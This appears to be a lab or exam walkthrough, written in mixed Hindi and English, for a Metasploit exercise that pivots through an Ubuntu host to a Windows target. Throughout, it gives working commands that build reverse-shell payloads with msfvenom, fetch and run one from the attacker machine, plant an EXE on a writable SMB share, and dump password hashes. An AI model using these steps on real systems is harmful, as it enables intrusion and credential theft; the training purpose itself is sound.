@@ -1,0 +1,191 @@
+Metasploit All-in-One Combined Lab / Exam Walkthrough  
+(Single End-to-End Exercise covering all 5 Labs)
+
+---
+
+### Scenario (Exam Style)
+
+Aapko ek company network assess karna hai.
+
+Network Layout:
+
+- Attacker → Your Kali machine
+- Pivot Machine → Ubuntu (accessible from your Kali)
+- Internal Target → Windows machine (not directly reachable)
+
+Given Information (White-box style):
+- Pivot machine pe SSH access mil sakta hai (ya aapko compromise karna hoga)
+- Internal Windows machine pe:
+  - Guest writable SMB share exist karta hai
+  - Scheduled task automatically EXE files ko run + delete karta hai
+  - Sirf outbound HTTPS allowed hai
+- Goal: Internal Windows machine pe SYSTEM access lena + flag nikalna + hashes dump karna
+
+---
+
+### Complete Step-by-Step Methodology
+
+### Phase 1: Reconnaissance & Scanning (Lab 1 + Lab 2)
+
+msfconsole -q
+workspace -a final_exam
+db_status
+
+# Scan Pivot machine
+db_nmap -sS -sV -O <PIVOT_IP>
+
+# Useful scanners
+use auxiliary/scanner/portscan/tcp
+set RHOSTS <PIVOT_IP>
+set PORTS 1-10000
+run
+
+use auxiliary/scanner/smb/smb_version
+set RHOSTS <PIVOT_IP>
+run
+Note down: Open ports, services, OS.
+
+---
+
+### Phase 2: Compromise the Pivot (Lab 2 + Lab 4)
+
+Option A – If SSH credentials known:
+ssh user@<PIVOT_IP>
+Option B – Generate Payload & Get Session:
+msfvenom -p linux/x64/meterpreter/reverse_tcp \
+LHOST=<KALI_IP> LPORT=4444 -f elf -o pivot.bin
+
+# Transfer file (python server / scp / curl)
+python3 -m http.server 8000
+
+# On Pivot
+curl -O http://<KALI_IP>:8000/pivot.bin
+chmod +x pivot.bin
+./pivot.bin
+Handler:
+use exploit/multi/handler
+set payload linux/x64/meterpreter/reverse_tcp
+set LHOST <KALI_IP>
+set LPORT 4444
+exploit -j
+```bash
+sessions -i 1
+background
+
+---
+
+### Phase 3: Pivoting Setup (Lab 5)
+
+bash
+route add <WINDOWS_IP> 255.255.255.255 1
+# or full network
+route add 192.168.x.0 255.255.255.0 1
+
+route print
+
+Ab aap internal Windows machine tak Metasploit se reach kar sakte ho.
+
+---
+
+### Phase 4: Scan Internal Windows Target (Lab 2)
+
+bash
+use auxiliary/scanner/portscan/tcp
+set RHOSTS <WINDOWS_IP>
+run
+
+use auxiliary/scanner/netbios/nbname
+set RHOSTS <WINDOWS_IP>
+run
+
+use auxiliary/scanner/smb/smb_version
+set RHOSTS <WINDOWS_IP>
+run
+
+use auxiliary/scanner/smb/smb_enumshares
+set RHOSTS <WINDOWS_IP>
+set SMBUser guest
+set SMBPass ""
+run
+
+Confirm guest writable share.
+
+---
+
+### Phase 5: Payload Generation for Windows (Lab 4 – Most Critical)
+
+Kyunki sirf outbound HTTPS allowed hai + staged payload fail ho sakta hai:
+
+bash
+msfvenom -p windows/x64/meterpreter_reverse_https \
+LHOST=<KALI_IP> \
+LPORT=443 \
+-f exe \
+-o shell.exe
+
+**Handler ready rakho:**
+bash
+use exploit/multi/handler
+set payload windows/x64/meterpreter_reverse_https
+set LHOST <KALI_IP>
+set LPORT 443
+set ExitOnSession false
+exploit -j
+
+---
+
+### Phase 6: Deliver Payload via SMB Share (Lab 2 + Lab 4)
+
+bash
+smbclient //<WINDOWS_IP>/public -N
+# or
+smbclient //<WINDOWS_IP>/public -U guest%
+
+put shell.exe
+
+Scheduled task automatically EXE ko run karega → aapka session aa jayega.
+
+---
+
+### Phase 7: Post-Exploitation (Lab 3)
+
+bash
+sessions -i 2          # Windows session
+
+getuid                 # Should be SYSTEM or high privilege
+getpid
+ps
+migrate <stable_PID>   # lsass.exe recommended
+
+getsystem
+hashdump
+
+search -f flag.txt
+search -f *flag* -d C:\\
+cat <path_to_flag>
+
+sysinfo
+screenshot
+
+---
+
+### Phase 8: Cleanup
+
+bash
+route flush
+sessions -K
+`
+
+---
+
+### Skills Used from Each Lab
+
+| Lab                        | Skills Applied in this Exercise      |
+|---------------------------|--------------------------------------|
+| 1. Introduction           | msfconsole, set/setg, sessions, workspace |
+| 2. Scanning & Exploitation| Port scan, SMB/NetBIOS, db_nmap, smbclient |
+| 3. Post-Exploitation      | migrate, getsystem, hashdump, search, flag |
+| 4. Payload Generation     | msfvenom stageless HTTPS, handler    |
+| 5. Pivoting               | route add, route print, route flush  |
+
+---
